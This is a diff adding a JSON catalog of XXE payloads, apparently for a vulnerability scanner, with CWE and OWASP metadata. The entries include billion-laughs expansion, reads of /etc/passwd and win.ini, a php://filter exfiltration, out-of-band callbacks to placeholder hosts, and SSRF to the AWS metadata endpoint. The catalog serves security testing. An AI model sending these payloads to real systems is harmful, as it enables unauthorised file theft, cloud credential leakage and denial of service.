@@ -1,0 +1,282 @@
+{
+  "category": "xxe",
+  "entries": [
+    {
+      "category": "xxe",
+      "confidence": "tentative",
+      "cwe": 611,
+      "id": "xxe-billion-laughs-check",
+      "indicators": [],
+      "kind": "xml_body",
+      "mode": "probe",
+      "owasp": "A05:2021",
+      "payload": "<?xml version=\"1.0\" encoding=\"UTF-8\"?>\n<!DOCTYPE lolz [\n  <!ENTITY lol \"lol\">\n  <!ENTITY lol2 \"&lol;&lol;\">\n  <!ENTITY lol3 \"&lol2;&lol2;\">\n]>\n<root><search>&lol3;</search></root>",
+      "provenance": [
+        {
+          "file": "scripts/agent.py",
+          "license": "Apache-2.0",
+          "name": "testing-for-xxe-injection-vulnerabilities",
+          "skill_version": "1.0",
+          "source": "skill",
+          "symbol": "XXE_PAYLOADS"
+        }
+      ],
+      "severity": "high",
+      "tags": [],
+      "technique": "billion-laughs-check"
+    },
+    {
+      "category": "xxe",
+      "confidence": "tentative",
+      "cwe": 611,
+      "id": "xxe-file-read-linux",
+      "indicators": [],
+      "kind": "xml_body",
+      "mode": "probe",
+      "owasp": "A05:2021",
+      "payload": "<?xml version=\"1.0\" encoding=\"UTF-8\"?>\n<!DOCTYPE foo [\n  <!ENTITY xxe SYSTEM \"file:///etc/passwd\">\n]>\n<root><search>&xxe;</search></root>",
+      "provenance": [
+        {
+          "file": "scripts/agent.py",
+          "license": "Apache-2.0",
+          "name": "testing-for-xxe-injection-vulnerabilities",
+          "skill_version": "1.0",
+          "source": "skill",
+          "symbol": "XXE_PAYLOADS"
+        }
+      ],
+      "severity": "high",
+      "tags": [],
+      "technique": "file-read-linux"
+    },
+    {
+      "category": "xxe",
+      "confidence": "tentative",
+      "cwe": 611,
+      "id": "xxe-file-read-windows",
+      "indicators": [],
+      "kind": "xml_body",
+      "mode": "probe",
+      "owasp": "A05:2021",
+      "payload": "<?xml version=\"1.0\" encoding=\"UTF-8\"?>\n<!DOCTYPE foo [\n  <!ENTITY xxe SYSTEM \"file:///c:/windows/win.ini\">\n]>\n<root><search>&xxe;</search></root>",
+      "provenance": [
+        {
+          "file": "scripts/agent.py",
+          "license": "Apache-2.0",
+          "name": "testing-for-xxe-injection-vulnerabilities",
+          "skill_version": "1.0",
+          "source": "skill",
+          "symbol": "XXE_PAYLOADS"
+        }
+      ],
+      "severity": "high",
+      "tags": [],
+      "technique": "file-read-windows"
+    },
+    {
+      "category": "xxe",
+      "confidence": "firm",
+      "cwe": 611,
+      "id": "xxe-oob-external-entity",
+      "indicators": [
+        "OOB HTTP interaction"
+      ],
+      "kind": "xml_body",
+      "mode": "probe",
+      "owasp": "A05:2021",
+      "payload": "<?xml version=\"1.0\"?><!DOCTYPE r [<!ENTITY xxe SYSTEM \"http://{{OOB_DOMAIN}}/{{OOB_TOKEN}}\">]><r>&xxe;</r>",
+      "provenance": [
+        {
+          "ref": "PortSwigger - Blind XXE",
+          "source": "curated"
+        }
+      ],
+      "severity": "high",
+      "tags": [
+        "oob",
+        "xxe"
+      ],
+      "technique": "oob-external-entity"
+    },
+    {
+      "category": "xxe",
+      "confidence": "tentative",
+      "cwe": 611,
+      "id": "xxe-oob-http",
+      "indicators": [],
+      "kind": "xml_body",
+      "mode": "probe",
+      "owasp": "A05:2021",
+      "payload": "<?xml version=\"1.0\" encoding=\"UTF-8\"?>\n<!DOCTYPE foo [\n  <!ENTITY xxe SYSTEM \"http://{callback}/xxe-test\">\n]>\n<root><search>&xxe;</search></root>",
+      "provenance": [
+        {
+          "file": "scripts/agent.py",
+          "license": "Apache-2.0",
+          "name": "testing-for-xxe-injection-vulnerabilities",
+          "skill_version": "1.0",
+          "source": "skill",
+          "symbol": "XXE_PAYLOADS"
+        }
+      ],
+      "severity": "high",
+      "tags": [],
+      "technique": "oob-http"
+    },
+    {
+      "category": "xxe",
+      "confidence": "tentative",
+      "cwe": 611,
+      "id": "xxe-oob-parameter-entity",
+      "indicators": [],
+      "kind": "xml_body",
+      "mode": "probe",
+      "owasp": "A05:2021",
+      "payload": "<?xml version=\"1.0\" encoding=\"UTF-8\"?>\n<!DOCTYPE foo [\n  <!ENTITY % xxe SYSTEM \"http://{callback}/xxe-param\">\n  %xxe;\n]>\n<root><search>test</search></root>",
+      "provenance": [
+        {
+          "file": "scripts/agent.py",
+          "license": "Apache-2.0",
+          "name": "testing-for-xxe-injection-vulnerabilities",
+          "skill_version": "1.0",
+          "source": "skill",
+          "symbol": "XXE_PAYLOADS"
+        }
+      ],
+      "severity": "high",
+      "tags": [],
+      "technique": "oob-parameter-entity"
+    },
+    {
+      "category": "xxe",
+      "confidence": "firm",
+      "cwe": 611,
+      "id": "xxe-oob-parameter-entity-2",
+      "indicators": [
+        "OOB interaction fetching the external DTD"
+      ],
+      "kind": "xml_body",
+      "mode": "probe",
+      "owasp": "A05:2021",
+      "payload": "<?xml version=\"1.0\"?><!DOCTYPE r [<!ENTITY % ext SYSTEM \"http://{{OOB_DOMAIN}}/{{OOB_TOKEN}}.dtd\"> %ext;]><r>x</r>",
+      "provenance": [
+        {
+          "ref": "PortSwigger - Blind XXE with out-of-band interaction via parameter entities",
+          "source": "curated"
+        }
+      ],
+      "severity": "high",
+      "tags": [
+        "blind",
+        "oob",
+        "xxe"
+      ],
+      "technique": "oob-parameter-entity"
+    },
+    {
+      "category": "xxe",
+      "confidence": "tentative",
+      "cwe": 611,
+      "id": "xxe-php-filter",
+      "indicators": [],
+      "kind": "xml_body",
+      "mode": "probe",
+      "owasp": "A05:2021",
+      "payload": "<?xml version=\"1.0\" encoding=\"UTF-8\"?>\n<!DOCTYPE foo [\n  <!ENTITY xxe SYSTEM \"php://filter/convert.base64-encode/resource=/etc/passwd\">\n]>\n<root><search>&xxe;</search></root>",
+      "provenance": [
+        {
+          "file": "scripts/agent.py",
+          "license": "Apache-2.0",
+          "name": "testing-for-xxe-injection-vulnerabilities",
+          "skill_version": "1.0",
+          "source": "skill",
+          "symbol": "XXE_PAYLOADS"
+        }
+      ],
+      "severity": "high",
+      "tags": [],
+      "technique": "php-filter"
+    },
+    {
+      "category": "xxe",
+      "confidence": "tentative",
+      "cwe": 611,
+      "id": "xxe-php-filter-exfil",
+      "indicators": [
+        "base64 blob decoding to root:x:"
+      ],
+      "kind": "xml_body",
+      "mode": "aggressive",
+      "owasp": "A05:2021",
+      "payload": "<?xml version=\"1.0\"?><!DOCTYPE r [<!ENTITY xxe SYSTEM \"php://filter/convert.base64-encode/resource=/etc/passwd\">]><r>&xxe;</r>",
+      "provenance": [
+        {
+          "ref": "HackTricks XXE - php://filter wrapper",
+          "source": "curated"
+        }
+      ],
+      "severity": "high",
+      "tags": [
+        "lfi",
+        "php",
+        "xxe"
+      ],
+      "technique": "php-filter-exfil"
+    },
+    {
+      "category": "xxe",
+      "confidence": "tentative",
+      "cwe": 611,
+      "id": "xxe-ssrf-metadata",
+      "indicators": [],
+      "kind": "xml_body",
+      "mode": "probe",
+      "owasp": "A05:2021",
+      "payload": "<?xml version=\"1.0\" encoding=\"UTF-8\"?>\n<!DOCTYPE foo [\n  <!ENTITY xxe SYSTEM \"http://169.254.169.254/latest/meta-data/\">\n]>\n<root><search>&xxe;</search></root>",
+      "provenance": [
+        {
+          "file": "scripts/agent.py",
+          "license": "Apache-2.0",
+          "name": "testing-for-xxe-injection-vulnerabilities",
+          "skill_version": "1.0",
+          "source": "skill",
+          "symbol": "XXE_PAYLOADS"
+        }
+      ],
+      "severity": "high",
+      "tags": [],
+      "technique": "ssrf-metadata"
+    },
+    {
+      "category": "xxe",
+      "confidence": "firm",
+      "cwe": 611,
+      "id": "xxe-xxe-ssrf-imds",
+      "indicators": [
+        "ami-id",
+        "instance-id"
+      ],
+      "kind": "xml_body",
+      "mode": "aggressive",
+      "owasp": "A05:2021",
+      "payload": "<?xml version=\"1.0\"?><!DOCTYPE r [<!ENTITY xxe SYSTEM \"http://169.254.169.254/latest/meta-data/\">]><r>&xxe;</r>",
+      "provenance": [
+        {
+          "ref": "PortSwigger - Exploiting XXE to perform SSRF",
+          "source": "curated"
+        }
+      ],
+      "severity": "critical",
+      "tags": [
+        "aws",
+        "ssrf",
+        "xxe"
+      ],
+      "technique": "xxe-ssrf-imds"
+    }
+  ],
+  "generators": [
+    "extract_skills@54a79883",
+    "extract_vault@621072a"
+  ],
+  "schema_version": 1
+}
